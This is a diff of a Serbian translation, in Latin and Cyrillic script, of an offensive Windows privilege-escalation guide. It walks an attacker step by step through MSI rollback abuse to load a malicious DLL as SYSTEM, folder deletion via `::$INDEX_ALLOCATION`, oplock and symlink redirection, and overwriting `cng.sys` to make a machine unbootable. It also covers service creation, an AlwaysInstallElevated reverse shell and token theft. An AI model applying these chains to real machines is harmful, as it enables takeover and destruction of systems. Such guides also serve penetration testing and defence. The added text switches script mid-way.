+Za korisnika koji nije administrator, `SetEEUIDirectoryAndFilter` oponaša identitet pozivaoca samo dok otvara navedenu putanju sa opcijama `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS` i `FILE_FLAG_OPEN_REPARSE_POINT`. Time se dokazuje da pozivalac može da obriše fasciklu i sprečava praćenje tačke za ponovno raščlanjivanje, ali se **ne** povezuje provereni objekat datoteke sa kasnijim čišćenjem niti dokazuje da ga je napravio Windows Installer.<sup>[[41]](#references)</sup>
 
-Nakon `MsiBeginTransactionW`, `SetEEUIDirectoryAndFilter` zakazuje čišćenje putanje kao fascikle bez obzira na argument filtera koji je prosledio pozivalac. Servis upisuje imenovanu vrednost `REG_DWORD` pod `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages`: naziv vrednosti je putanja pod kontrolom pozivaoca, a podatak `0x00000002` je oznaka fascikle. `CleanupTempPackages(NULL, FALSE)` zatim neposredno započinje čišćenje. Njegov proces koji radi sa povišenim privilegijama nabraja vrednosti u registru i prosleđuje stavke koje predstavljaju fascikle rekurzivnoj funkciji `FDeleteFolder` bez provere porekla putanje. Ako uobičajeno uklanjanje ne uspe, kod takođe poziva `LockdownPath`, briše atribute datoteke i pokušava ponovo.<sup>[[41]](#references)</sup>
+Nakon poziva `MsiBeginTransactionW`, `SetEEUIDirectoryAndFilter` zakazuje putanju kao fasciklu, bez obzira na argument filtera koji je prosledio pozivalac. Usluga upisuje imenovanu vrednost `REG_DWORD` u `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages`: naziv vrednosti je putanja koju kontroliše pozivalac, a podatak `0x00000002` označava fasciklu. Zatim `CleanupTempPackages(NULL, FALSE)` neposredno pokreće čišćenje. Njен privilegovani radni proces nabraja vrednosti registra i prosleđuje stavke fascikli funkciji za rekurzivno brisanje `FDeleteFolder`, bez provere porekla putanje. Ako uobičajeno uklanjanje ne uspe, kod poziva i `LockdownPath`, briše atribute datoteke i pokušava ponovo.<sup>[[41]](#references)</sup>
 
-Minimalni redosled poziva rekonstruisan iz `msi.dll` jeste:<sup>[[41]](#references)</sup>
+Minimalni niz poziva rekonstruisan iz `msi.dll` je:<sup>[[41]](#references)</sup>
 
 ```c
 CreateDirectoryW(L"C:\\Config.Msi", NULL);
@@ -2345,96 +2345,96 @@ server->SetEEUIDirectoryAndFilter(L"C:\\Config.Msi", 0);
 server->CleanupTempPackages(NULL, FALSE);
 ```
 
-Korisna mogućnost ovde je ponovna upotreba putanje, a ne preusmeravanje pomoću junction-a. Registrujte `C:\Config.Msi` koji je kreirao napadač, uklonite ga i pustite da Windows Installer kasnije ponovo napravi direktorijum na istoj putanji, sa zaštićenim podacima za rollback. Postupak čišćenja veruje zastarelom imenu `TempPackages` i briše novi direktorijum kao SYSTEM. Time se zaobilazi predviđena zaštitna granica zasnovana na `FILE_FLAG_OPEN_REPARSE_POINT` i proveri pouzdanosti preusmeravanja, jer reparse point nije potreban.<sup>[[41]](#references)</sup>
+Korisni primitivni mehanizam je ponovno korišćenje putanje, a ne preusmeravanje pomoću spojnice. Registrujte fasciklu `C:\Config.Msi` koju je napravio napadač, uklonite je i dozvolite programu Windows Installer da kasnije ponovo napravi istu putanju sa zaštićenim podacima za vraćanje promena. Čišćenje veruje zastarelom nazivu `TempPackages` i briše novu fasciklu kao SYSTEM. Time se zaobilaze predviđeno ograničenje koje nameće `FILE_FLAG_OPEN_REPARSE_POINT` i ublažavanje rizika od poverenja u preusmeravanja, jer nije potrebna tačka za ponovno raščlanjivanje.<sup>[[41]](#references)</sup>
 
-Ova mogućnost brisanja uklapa se u lanac rollback-a opisan u nastavku: sačuvajte zaseban zapis `Installer\Folders`, izbrišite zaštićeni `C:\Config.Msi`, ponovo ga napravite sa NULL DACL-om i zadržite handle kojem je dodeljen `WRITE_DAC` pre nego što instalacioni program pooštri DACL. Prethodno otvoreni handle može da vrati permisivan DACL pomoću `NtSetSecurityObject`, nakon čega generisani `.rbs` može da se zameni pre nastavka rollback-a.<sup>[[41]](#references)</sup>
+Ovaj mehanizam brisanja uklapa se u lanac vraćanja promena u nastavku: sačuvajte zaseban zapis `Installer\Folders`, obrišite zaštićenu fasciklu `C:\Config.Msi`, ponovo je napravite sa NULL DACL-om i zadržite ručicu sa pravom `WRITE_DAC` pre nego što instalacioni program učvrsti DACL. Unapred otvorenom ručicom može se vratiti permisivni DACL pomoću `NtSetSecurityObject`, nakon čega se generisana datoteka `.rbs` može zameniti pre nastavka vraćanja promena.<sup>[[41]](#references)</sup>
 
-Microsoft je ispravio ovu putanju tako što je sprečio `CMsiTransaction::SetEEUIDirectoryAndFilter` da pozove `ScheduleFileOrFolderDelete` kada je nova kontrola funkcionalnosti omogućena. COM poziv i dalje može da prijavi uspeh, ali više ne upisuje putanju koju kontroliše napadač u `TempPackages`. Primenite bezbednosna ažuriranja za Windows iz aprila 2025. umesto da uspešan povratak metode koristite kao proveru da li je zakrpa instalirana.<sup>[[41]](#references)[[42]](#references)</sup>
+Microsoft je ispravio ovaj put tako što je sprečio `CMsiTransaction::SetEEUIDirectoryAndFilter` da pozove `ScheduleFileOrFolderDelete` kada je omogućena nova kontrola funkcije. COM poziv i dalje može da vrati uspeh, ali više ne dodaje putanju koju kontroliše napadač u `TempPackages`. Instalirajte bezbednosna ažuriranja za Windows iz aprila 2025. umesto da uspešan povratni rezultat metode koristite kao proveru da li je zakrpa primenjena.<sup>[[41]](#references)[[42]](#references)</sup>
 
-Sažeti postupak je sledeći:
+Sažeta tehnika je sledeća:
 
-1. **Faza 1 – Priprema za preuzimanje kontrole (ostavite `C:\Config.Msi` praznim)**
+1. **Faza 1 – Priprema za preuzimanje (ostavite `C:\Config.Msi` praznim)**
 
 - Korak 1: Instalirajte MSI
-    - Napravite `.msi` koji instalira bezopasnu datoteku (npr. `dummy.txt`) u fasciklu u koju se može pisati (`TARGETDIR`).
-    - Označite instalacioni program kao **„UAC kompatibilan“**, tako da ga može pokrenuti **korisnik bez administratorskih prava**.
-    - Posle instalacije zadržite otvoren **handle** datoteke.
+    - Napravite `.msi` koji instalira bezopasnu datoteku (npr. `dummy.txt`) u fasciklu u koju je moguće upisivati (`TARGETDIR`).
+    - Označite instalacioni program kao **„UAC Compliant“**, tako da ga **korisnik bez administratorskih privilegija** može pokrenuti.
+    - Ostavite otvoren **rukovalac** za datoteku nakon instalacije.
 
 - Korak 2: Započnite deinstalaciju
     - Deinstalirajte isti `.msi`.
-    - Proces deinstalacije počinje da premešta datoteke u `C:\Config.Msi` i da ih preimenuje u datoteke `.rbf` (rezervne kopije za rollback).
-    - **Periodično proveravajte otvoreni handle datoteke** pomoću `GetFinalPathNameByHandle` da biste otkrili kada datoteka postane `C:\Config.Msi\<random>.rbf`.
+    - Proces deinstalacije počinje premeštanje datoteka u `C:\Config.Msi` i njihovo preimenovanje u `.rbf` datoteke (rezervne kopije za vraćanje).
+    - **Proveravajte otvoreni rukovalac datoteke** pomoću `GetFinalPathNameByHandle` da biste otkrili kada datoteka postane `C:\Config.Msi\<random>.rbf`.
 
 - Korak 3: Prilagođena sinhronizacija
     - `.msi` sadrži **prilagođenu radnju deinstalacije (`SyncOnRbfWritten`)** koja:
-        - Šalje signal kada je `.rbf` zapisan.
-        - Zatim **čeka** drugi događaj pre nego što nastavi deinstalaciju.
+        - Signalizira kada je `.rbf` upisana.
+        - Zatim **čeka** na drugi događaj pre nego što nastavi deinstalaciju.
 
 - Korak 4: Sprečite brisanje datoteke `.rbf`
-    - Kada primite signal, **otvorite datoteku `.rbf`** bez `FILE_SHARE_DELETE` — to **sprečava njeno brisanje**.
-    - Zatim **pošaljite povratni signal** kako bi deinstalacija mogla da se završi.
-    - Windows Installer ne uspeva da izbriše `.rbf`, a pošto ne može da izbriše sav sadržaj, **`C:\Config.Msi` se ne uklanja**.
+    - Kada se signalizira, **otvorite datoteku `.rbf`** bez `FILE_SHARE_DELETE` — to **sprečava njeno brisanje**.
+    - Zatim **pošaljite signal nazad** kako bi deinstalacija mogla da se završi.
+    - Windows Installer ne uspeva da izbriše datoteku `.rbf` i, pošto ne može da izbriše sav sadržaj, **`C:\Config.Msi` se ne uklanja**.
 
-- Korak 5: Ručno izbrišite `.rbf`
+- Korak 5: Ručno izbrišite datoteku `.rbf`
     - Vi (napadač) ručno brišete datoteku `.rbf`.
-    - Sada je **`C:\Config.Msi` prazan** i spreman za preuzimanje kontrole.
+    - Sada je **`C:\Config.Msi` prazna** i spremna za preuzimanje.
 
-> U ovom trenutku **aktivirajte ranjivost za proizvoljno brisanje fascikle na nivou SYSTEM** da biste izbrisali `C:\Config.Msi`.
+> U ovom trenutku **aktivirajte ranjivost koja omogućava brisanje proizvoljne fascikle na nivou SYSTEM naloga** da biste izbrisali `C:\Config.Msi`.
 
-2. **Faza 2 – Zamena rollback skripti zlonamernim skriptama**
+2. **Faza 2 – Zamena skripti za vraćanje zlonamernim skriptama**
 
-- Korak 6: Ponovo napravite `C:\Config.Msi` sa slabim ACL-ovima
-    - Sami ponovo napravite fasciklu `C:\Config.Msi`.
-    - Postavite **slabe DACL-ove** (npr. Everyone:F) i **zadržite otvoren handle** sa `WRITE_DAC`.
+- Korak 6: Ponovo napravite `C:\Config.Msi` sa slabim ACL dozvolama
+    - Ponovo sami napravite fasciklu `C:\Config.Msi`.
+    - Postavite **slabe DACL-ove** (npr. Everyone:F) i **zadržite otvoren rukovaoc** sa `WRITE_DAC`.
 
-- Korak 7: Pokrenite još jednu instalaciju
-    - Ponovo instalirajte `.msi`, uz:
-        - `TARGETDIR`: Lokaciju u koju se može pisati.
-        - `ERROROUT`: Promenljivu koja izaziva prinudni neuspeh.
-    - Ova instalacija će poslužiti da ponovo pokrene **rollback**, koji čita `.rbs` i `.rbf`.
+- Korak 7: Pokrenite drugu instalaciju
+    - Ponovo instalirajte `.msi` pomoću:
+        - `TARGETDIR`: Lokacija u koju je moguće upisivati.
+        - `ERROROUT`: Promenljiva koja izaziva prinudni neuspeh.
+    - Ova instalacija će se ponovo koristiti za pokretanje **vraćanja u prethodno stanje** , koje čita `.rbs` i `.rbf`.
 
-- Korak 8: Pratite pojavu `.rbs`
-    - Koristite `ReadDirectoryChangesW` da pratite `C:\Config.Msi` dok se ne pojavi novi `.rbs`.
-    - Zabeležite njegovo ime datoteke.
+- Korak 8: Nadgledajte pojavu datoteke `.rbs`
+    - Koristite `ReadDirectoryChangesW` za nadgledanje lokacije `C:\Config.Msi` dok se ne pojavi nova datoteka `.rbs`.
+    - Zabeležite njen naziv datoteke.
 
-- Korak 9: Sinhronizujte se pre rollback-a
+- Korak 9: Sinhronizacija pre vraćanja u prethodno stanje
     - `.msi` sadrži **prilagođenu radnju instalacije (`SyncBeforeRollback`)** koja:
-        - Šalje signal događaja kada se napravi `.rbs`.
+        - Signalizira događaj kada se kreira datoteka `.rbs`.
         - Zatim **čeka** pre nego što nastavi.
 
-- Korak 10: Ponovo primenite slabi ACL
+- Korak 10: Ponovo primenite slabe ACL-ove
     - Nakon prijema događaja `.rbs created`:
-        - Windows Installer **ponovo primenjuje stroge ACL-ove** na `C:\Config.Msi`.
-        - Ali pošto i dalje imate handle sa `WRITE_DAC`, možete **ponovo primeniti slabe ACL-ove**.
+        - Windows Installer **ponovo primenjuje snažne ACL-ove** na `C:\Config.Msi`.
+        - Ali pošto još uvek imate otvoren rukovaoc sa `WRITE_DAC`, možete ponovo **primeniti slabe ACL-ove** .
 
-> ACL-ovi se **proveravaju samo pri otvaranju handle-a**, tako da i dalje možete da pišete u fasciklu.
+> ACL-ovi se **proveravaju samo pri otvaranju rukovaoca**, tako da i dalje možete upisivati u fasciklu.
 
-- Korak 11: Postavite lažne `.rbs` i `.rbf`
-    - Prepišite datoteku `.rbs` **lažnom rollback skriptom** koja nalaže Windows-u da:
+- Korak 11: Postavite lažne datoteke `.rbs` i `.rbf`
+    - Zamenite datoteku `.rbs` **lažnom skriptom za vraćanje u prethodno stanje** koja nalaže Windows-u da:
         - Vrati vašu datoteku `.rbf` (zlonamerni DLL) na **privilegovanu lokaciju** (npr. `C:\Program Files\Common Files\microsoft shared\ink\HID.DLL`).
-    - Postavite svoj lažni `.rbf` koji sadrži **zlonamerni DLL sa payload-om na nivou SYSTEM**.
+    - Postavite lažnu datoteku `.rbf` koja sadrži **zlonamerni DLL sadržaj na nivou SYSTEM-a**.
 
-- Korak 12: Pokrenite rollback
-    - Pošaljite signal za sinhronizaciju kako bi instalacioni program nastavio.
-    - **Prilagođena radnja tipa 19 (`ErrorOut`)** konfigurisana je tako da **namerno izazove neuspeh instalacije** u poznatoj tački.
-    - To dovodi do **početka rollback-a**.
+- Korak 12: Pokrenite vraćanje u prethodno stanje
+    - Signalizirajte događaj sinhronizacije kako bi se instalacioni program nastavio.
+    - **Prilagođena radnja tipa 19 (`ErrorOut`)** podešena je da **namerno izazove neuspeh instalacije** u poznatom trenutku.
+    - To pokreće **vraćanje promena**.
 
-- Korak 13: SYSTEM instalira vaš DLL
+- Korak 13: SYSTEM instalira vašu DLL biblioteku
     - Windows Installer:
-        - Čita vaš zlonamerni `.rbs`.
-        - Kopira vaš DLL `.rbf` na ciljnu lokaciju.
-    - Sada se vaš **zlonamerni DLL nalazi na putanji sa koje ga SYSTEM učitava**.
+        - Čita vašu zlonamernu datoteku `.rbs`.
+        - Kopira vašu DLL biblioteku `.rbf` na ciljnu lokaciju.
+    - Sada imate **zlonamernu DLL biblioteku na putanji koju učitava SYSTEM**.
 
-- Završni korak: Izvršite kod kao SYSTEM
-    - Pokrenite pouzdani **binarni program koji automatski dobija povišena prava** (npr. `osk.exe`) i koji učitava DLL nad kojim ste preuzeli kontrolu.
-    - **Bum**: Vaš kod se izvršava **kao SYSTEM**.
+- Završni korak: izvršavanje SYSTEM koda
+    - Pokrenite pouzdani **binarni program koji se automatski pokreće sa povišenim privilegijama** (npr. `osk.exe`) i koji učitava DLL biblioteku čije ste učitavanje preusmerili.
+    - **Bum**: vaš kod se izvršava **kao SYSTEM**.
 
 
-### <span class="translation-source-anchor" id="od-proizvoljnog-brisanjapremeštanjapreimenovanja-datoteka-do-system-eop"></span><span class="translation-source-anchor" id="from-arbitrary-file-deletemoverename-to-system-eop"></span>Od proizvoljnog brisanja/premeštanja/preimenovanja datoteke do eskalacije privilegija na SYSTEM
+### <span class="translation-source-anchor" id="from-arbitrary-file-deletemoverename-to-system-eop"></span>Od proizvoljnog brisanja/pomeranja/preimenovanja datoteka do EoP-a na SYSTEM nivo
 
-Glavna tehnika sa MSI rollback-om (prethodna tehnika) pretpostavlja da možete da izbrišete **celu fasciklu** (npr. `C:\Config.Msi`). Ali šta ako vaša ranjivost omogućava samo **proizvoljno brisanje datoteke**?
+Glavna tehnika vraćanja MSI-ja (prethodna) podrazumeva da možete da izbrišete **celu fasciklu** (npr. `C:\Config.Msi`). Ali šta ako vaša ranjivost omogućava samo **proizvoljno brisanje datoteka** ?
 
-Mogli biste da iskoristite **unutrašnje mehanizme NTFS-a**: svaka fascikla ima skriveni alternativni tok podataka koji se zove:
+Mogli biste da iskoristite **interne mehanizme NTFS-a**: svaka fascikla ima skriveni alternativni tok podataka pod nazivom:
 
 ```
 C:\SomeFolder::$INDEX_ALLOCATION
@@ -2442,24 +2442,24 @@ C:\SomeFolder::$INDEX_ALLOCATION
 
 Ovaj tok čuva **metapodatke indeksa** fascikle.
 
-Dakle, ako **obrišete tok `::$INDEX_ALLOCATION`** fascikle, NTFS **uklanja celu fasciklu** iz sistema datoteka.
+Dakle, ako **izbrišete tok `::$INDEX_ALLOCATION`** neke fascikle, NTFS **uklanja celu fasciklu** iz sistema datoteka.
 
-To možete uraditi pomoću standardnih API-ja za brisanje datoteka, kao što su:
+To možete da uradite pomoću standardnih API-ja za brisanje datoteka, kao što je:
 ```c
 DeleteFileW(L"C:\\Config.Msi::$INDEX_ALLOCATION");
 ```
 
-> Iako pozivate API za brisanje *datoteke*, on **briše samu fasciklu**.
+> Iako pozivate API za brisanje *datoteke* , on **briše samu fasciklu**.
 
-### <span class="translation-source-anchor" id="from-folder-contents-delete-to-system-eop"></span>Od brisanja sadržaja fascikle do SYSTEM EoP
-Šta ako vam primitiv ne omogućava brisanje proizvoljnih datoteka ili fascikli, ali vam **omogućava brisanje *sadržaja* fascikle koju napadač kontroliše**?
+### <span class="translation-source-anchor" id="from-folder-contents-delete-to-system-eop"></span>Od brisanja sadržaja fascikle do EoP-a na SYSTEM nivo
+Šta ako vaš primitiv ne omogućava brisanje proizvoljnih datoteka/fascikli, ali **omogućava brisanje *sadržaja* fascikle koju kontroliše napadač**?
 
-1. Korak 1: Pripremite fasciklu i datoteku kao mamac
+1. Korak 1: Pripremite fasciklu i datoteku-mamac
 - Napravite: `C:\temp\folder1`
 - Unutar nje: `C:\temp\folder1\file1.txt`
 
 2. Korak 2: Postavite **oplock** na `file1.txt`
-- Oplock **pauzira izvršavanje** kada privilegovani proces pokuša da obriše `file1.txt`.
+- Oplock **pauzira izvršavanje** kada privilegovani proces pokuša da izbriše `file1.txt`.
 
 ```c
 // pseudo-code
@@ -2467,84 +2467,84 @@ RequestOplock("C:\\temp\\folder1\\file1.txt");
 WaitForDeleteToTriggerOplock();
 ```
 
-3. Korak 3: Pokrenite SYSTEM proces (npr. `SilentCleanup`)
-- Ovaj proces skenira fascikle (npr. `%TEMP%`) i pokušava da izbriše njihov sadržaj.
-- Kada stigne do `file1.txt`, **oplock se aktivira** i predaje kontrolu vašoj povratnoj funkciji.
+3. 3\. корак: Покрените SYSTEM процес (нпр. `SilentCleanup`)
+- Овај процес скенира фасцикле (нпр. `%TEMP%`) и покушава да избрише њихов садржај.
+- Када дође до `file1.txt`, **оплок се активира** и предаје контролу вашем повратном позиву.
 
-4. Korak 4: Unutar povratne funkcije za oplock – preusmerite brisanje
+4. 4\. корак: Унутар оплок повратног позива – преусмерите брисање
 
-- Opcija A: Premestite `file1.txt` na drugo mesto
-    - Time se prazni `folder1` bez prekidanja oplock-a.
-    - Nemojte direktno brisati `file1.txt` — to bi prerano oslobodilo oplock.
+- Опција А: Преместите `file1.txt` на друго место
+    - Тиме се празни `folder1` без прекидања оплока.
+    - Немојте директно брисати `file1.txt` — то би прерано ослободило оплок.
 
-- Opcija B: Pretvorite `folder1` u **junction**:
+- Опција Б: Претворите `folder1` у **спојницу**:
 
 ```bash
 # folder1 is now a junction to \RPC Control (non-filesystem namespace)
 mklink /J C:\temp\folder1 \\?\GLOBALROOT\RPC Control
 ```
 
-- Opcija C: Napravite **simboličku vezu** u `\RPC Control`:
+- Опција В: Направите **симболичку везу** у `\RPC Control`:
 ```bash
 # Make file1.txt point to a sensitive folder stream
 CreateSymlink("\\RPC Control\\file1.txt", "C:\\Config.Msi::$INDEX_ALLOCATION")
 ```
 
-> Ovo cilja interni NTFS tok koji čuva metapodatke fascikle — njegovim brisanjem briše se fascikla.
+> Ово циља NTFS интерни ток у ком се чувају метаподаци фасцикле — његовим брисањем брише се фасцикла.
 
-5. Korak 5: Oslobodite oplock
-- Proces SYSTEM nastavlja rad i pokušava da izbriše `file1.txt`.
-- Ali sada, zbog junction-a i symlink-a, zapravo briše:
+5. 5\. корак: Ослободите оплок
+- SYSTEM процес наставља рад и покушава да избрише `file1.txt`.
+- Али сада, због спојнице и симболичке везе, заправо брише:
 ```
 C:\Config.Msi::$INDEX_ALLOCATION
 ```
 
-**Rezultat**: SYSTEM briše `C:\Config.Msi`.
+**Резултат**: SYSTEM брише `C:\Config.Msi`.
 
-### <span class="translation-source-anchor" id="od-kreiranja-proizvoljne-fascikle-do-trajnog-dos-a"></span><span class="translation-source-anchor" id="from-arbitrary-folder-create-to-permanent-dos"></span>Od kreiranja proizvoljnog direktorijuma do trajnog DoS-a
+### <span class="translation-source-anchor" id="from-arbitrary-folder-create-to-permanent-dos"></span>Од прављења произвољне фасцикле до трајног ускраћивања услуге
 
-Iskoristite mogućnost koja vam dozvoljava da **kreirate proizvoljan direktorijum kao SYSTEM/admin** — čak i ako **ne možete da upisujete datoteke** niti **da podesite slabe dozvole**.
+Искористите примитив који вам омогућава да **направите произвољну фасциклу као SYSTEM/администратор** — чак и ако **не можете да уписујете датотеке** или **поставите слабе дозволе**.
 
-Kreirajte **direktorijum** (ne datoteku) sa imenom **kritičnog Windows drajvera**, na primer:
+Направите **фасциклу** (не датотеку) са именом **критичног Windows управљачког програма**, нпр.:
 ```
 C:\Windows\System32\cng.sys
 ```
 
-- Ova putanja obično odgovara drajveru u režimu kernela `cng.sys`.
-- Ako je **unapred kreirate kao fasciklu**, Windows neće uspeti da učita stvarni drajver pri pokretanju.
-- Zatim Windows tokom pokretanja pokušava da učita `cng.sys`.
-- Nailazi na fasciklu, **ne uspeva da pronađe stvarni drajver** i **ruši se ili zaustavlja pokretanje**.
-- **Ne postoji rezervna opcija**, niti je **oporavak moguć** bez spoljne intervencije (npr. popravke pokretanja ili pristupa disku).
+- Ова путања обично одговара управљачком програму у режиму језгра `cng.sys`.
+- Ако је **унапред направите као фасциклу**, Windows неће моћи да учита стварни управљачки програм при покретању.
+- Затим Windows покушава да учита `cng.sys` током покретања.
+- Наилази на фасциклу, **не успева да пронађе стварни управљачки програм** и **руши систем или зауставља покретање**.
+- **Нема резервне опције** ни **могућности опоравка** без спољне интервенције (нпр. поправке покретања или приступа диску).
 
-### <span class="translation-source-anchor" id="od-privilegovanih-putanja-za-logoverezervne-kopije--om-symlinks-do-proizvoljnog-prepisivanja-datoteka--boot-dos"></span><span class="translation-source-anchor" id="from-privileged-logbackup-paths--om-symlinks-to-arbitrary-file-overwrite--boot-dos"></span>Od privilegovanih putanja za logove i rezervne kopije + OM simboličkih veza do proizvoljnog prepisivanja datoteka / DoS-a pri pokretanju
+### <span class="translation-source-anchor" id="from-privileged-logbackup-paths--om-symlinks-to-arbitrary-file-overwrite--boot-dos"></span>Од привилегованих путања за евиденције/резервне копије и OM симболичких веза до произвољног преписивања датотека / ускраћивања покретања
 
-Kada **privilegovani servis** zapisuje logove ili izvozne datoteke na putanju pročitanu iz **konfiguracije u koju je moguće pisati**, preusmerite tu putanju pomoću **simboličkih veza Object Manager-a + NTFS tačaka montiranja** kako biste privilegovani upis pretvorili u proizvoljno prepisivanje datoteka (čak i **bez** privilegije SeCreateSymbolicLinkPrivilege).<sup>[[15]](#references)</sup>
+Када **привилегована услуга** уписује евиденције/извезене податке на путању прочитану из **конфигурације која се може мењати**, преусмерите ту путању помоћу **симболичких веза Object Manager-а и NTFS тачака монтирања** да бисте привилеговано уписивање претворили у произвољно преписивање (чак и **без** SeCreateSymbolicLinkPrivilege).<sup>[[15]](#references)</sup>
 
-**Preduslovi**
-- Napadač može da menja konfiguraciju u kojoj je sačuvana ciljna putanja (npr. `%ProgramData%\...\.ini`).
-- Mogućnost kreiranja tačke montiranja ka `\RPC Control` i OM simboličke veze za datoteku (James Forshaw [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools)).<sup>[[16]](#references)[[17]](#references)</sup>
-- Privilegovana operacija koja zapisuje na tu putanju (log, izvoz, izveštaj).
+**Захтеви**
+- Конфигурациона датотека у којој је сачувана циљна путања може да се мења од стране нападача (нпр. `%ProgramData%\...\.ini`).
+- Могућност креирања тачке монтирања на `\RPC Control` и симболичке везе до OM датотеке (James Forshaw [алати за тестирање симболичких веза](https://github.com/googleprojectzero/symboliclink-testing-tools)).<sup>[[16]](#references)[[17]](#references)</sup>
+- Привилегована операција која уписује податке на ту путању (дневник, извоз, извештај).
 
-**Primer niza koraka**
-1. Pročitajte konfiguraciju da biste utvrdili odredište privilegovanog loga, npr. `SMSLogFile=C:\users\iconics_user\AppData\Local\Temp\logs\log.txt` u `C:\ProgramData\ICONICS\IcoSetup64.ini`.
-2. Preusmerite putanju bez administratorskih prava:
+**Пример ланца**
+1. Прочитајте конфигурацију да бисте сазнали одредиште привилегованог дневника, нпр. `SMSLogFile=C:\users\iconics_user\AppData\Local\Temp\logs\log.txt` у `C:\ProgramData\ICONICS\IcoSetup64.ini`.
+2. Преусмерите путању без администраторских права:
 ```cmd
 mkdir C:\users\iconics_user\AppData\Local\Temp\logs
 CreateMountPoint C:\users\iconics_user\AppData\Local\Temp\logs \RPC Control
 CreateSymlink "\\RPC Control\\log.txt" "\\??\\C:\\Windows\\System32\\cng.sys"
 ```
-3. Sačekajte da privilegovana komponenta upiše log (npr. administrator pokrene „send test SMS“). Upis sada završava u `C:\Windows\System32\cng.sys`.
-4. Pregledajte prepisanu ciljnu datoteku (hex/PE parserom) da biste potvrdili oštećenje; ponovno pokretanje primorava Windows da učita izmenjenu putanju do drajvera → **DoS usled petlje pri pokretanju**. Ovo važi i za bilo koju zaštićenu datoteku koju će privilegovani servis otvoriti za pisanje.
+3. Сачекајте да привилегована компонента упише дневник (нпр. администратор покрене „пошаљи пробни SMS“). Упис се сада врши у `C:\Windows\System32\cng.sys`.
+4. Прегледајте преписано одредиште (хексадецималним/PE парсером) да бисте потврдили оштећење; поновно покретање приморава Windows да учита измењену путању управљачког програма → **DoS у облику петље при покретању**. Ово се може применити и на било коју заштићену датотеку коју ће привилегована услуга отворити ради уписа.
 
-> `cng.sys` se obično učitava iz `C:\Windows\System32\drivers\cng.sys`, ali ako kopija postoji u `C:\Windows\System32\cng.sys`, sistem može prvo pokušati da je učita, što je čini pouzdanom DoS metom za oštećene podatke.
+> `cng.sys` се обично учитава из `C:\Windows\System32\drivers\cng.sys`, али ако копија постоји у `C:\Windows\System32\cng.sys`, може прво да се покуша њено учитавање, што је чини поузданим одредиштем за DoS напад неважећим подацима.
 
 
 
-## <span class="translation-source-anchor" id="od-high-integrity-do-system"></span><span class="translation-source-anchor" id="from-high-integrity-to-system"></span>**Od visokog nivoa integriteta do SYSTEM-a**
+## <span class="translation-source-anchor" id="from-high-integrity-to-system"></span>**Од високог нивоа интегритета до SYSTEM-а**
 
-### <span class="translation-source-anchor" id="nova-usluga"></span><span class="translation-source-anchor" id="new-service"></span>**Novi servis**
+### <span class="translation-source-anchor" id="new-service"></span>**Нова услуга**
 
-Ako već izvršavate proces visokog nivoa integriteta, **put do SYSTEM-a** može biti jednostavan: dovoljno je **napraviti i pokrenuti novi servis**:
+Ако већ радите у процесу са високим нивоом интегритета, **пут до SYSTEM-а** може бити једноставан: само **креирајте и покрените нову услугу**:
 
 ```
 sc create newservicename binPath= "C:\windows\system32\notepad.exe"
@@ -2552,89 +2552,89 @@ sc start newservicename
 ```
 
 > [!TIP]
-> Kada pravite binarnu datoteku servisa, uverite se da je servis validan ili da binarna datoteka dovoljno brzo obavi potrebne radnje, jer će, ako servis nije validan, biti ugašen za 20 sekundi.
+> Приликом креирања бинарне датотеке услуге проверите да ли је она важећа услуга или да ли бинарна датотека брзо обавља потребне радње, јер ће бити угашена након 20 секунди ако није важећа услуга.
 
 ### AlwaysInstallElevated
 
-Iz procesa sa visokim integritetom možete pokušati da **omogućite stavke AlwaysInstallElevated u registru** i **instalirate** reverse shell pomoću _**.msi**_ omotača.\
-[Više informacija o odgovarajućim ključevima registra i o tome kako instalirati _.msi_ paket nalazi se ovde.](#alwaysinstallelevated)
+Из процеса са високим нивоом интегритета можете покушати да **укључите ставке регистра AlwaysInstallElevated** и **инсталирате** обрнуту командну шкољку помоћу омотача _**.msi**_ .\
+[Више информација о повезаним кључевима регистра и начину инсталирања _.msi_ пакета налази се овде.](#alwaysinstallelevated)
 
-### <span class="translation-source-anchor" id="high--seimpersonate-privilege-to-system"></span>Visok integritet + privilegija SeImpersonate za pristup kao System
+### <span class="translation-source-anchor" id="high--seimpersonate-privilege-to-system"></span>Висок ниво интегритета + привилегија SeImpersonate до SYSTEM-а
 
-**Ovde možete** [**pronaći kod**](seimpersonate-from-high-to-system.md)**.**
+**Можете** [**овде пронаћи код**](seimpersonate-from-high-to-system.md).
 
-### <span class="translation-source-anchor" id="from-sedebug--seimpersonate-to-full-token-privileges"></span>Od SeDebug + SeImpersonate do svih privilegija tokena
+### <span class="translation-source-anchor" id="from-sedebug--seimpersonate-to-full-token-privileges"></span>Од SeDebug + SeImpersonate до пуних привилегија токена
 
-Ako imate te privilegije tokena (verovatno ćete ih naći u procesu koji već ima visok integritet), moći ćete da **otvorite gotovo svaki proces** (osim zaštićenih procesa) pomoću privilegije SeDebug, **kopirate token** procesa i kreirate **proizvoljan proces sa tim tokenom**.\
-Kod ove tehnike se obično **bira bilo koji proces koji se izvršava kao SYSTEM i ima sve privilegije tokena** (_da, postoje SYSTEM procesi koji nemaju sve privilegije tokena_).\
-**Ovde možete pronaći** [**primer koda koji primenjuje predloženu tehniku**](sedebug-+-seimpersonate-copy-token.md)**.**
+Ако имате те привилегије токена (вероватно ћете их наћи у процесу који већ има висок ниво интегритета), моћи ћете да **отворите готово сваки процес** (осим заштићених процеса) помоћу привилегије SeDebug, **копирате токен** процеса и креирате **произвољан процес помоћу тог токена**.\
+Овом техником се обично **бира било који процес који ради као SYSTEM и има све привилегије токена** (_да, можете пронаћи SYSTEM процесе без свих привилегија токена_).\
+**Овде можете пронаћи** [**пример кода који извршава предложену технику**](sedebug-+-seimpersonate-copy-token.md).
 
-### <span class="translation-source-anchor" id="named-pipes"></span>**Imenovane cevi**
+### <span class="translation-source-anchor" id="named-pipes"></span>**Именоване цеви**
 
-Ovu tehniku meterpreter koristi za eskalaciju u `getsystem`. Tehnika se sastoji od **pravljenja cevi, a zatim pravljenja servisa ili zloupotrebe postojećeg servisa da bi se pisalo u tu cev**. Zatim će **server** koji je napravio cev i koristi privilegiju **`SeImpersonate`** moći da **preuzme identitet na osnovu tokena** klijenta cevi (servisa) i tako stekne SYSTEM privilegije.\
-Ako želite da [**saznate više o imenovanim cevima, pročitajte ovo**](#named-pipe-client-impersonation).\
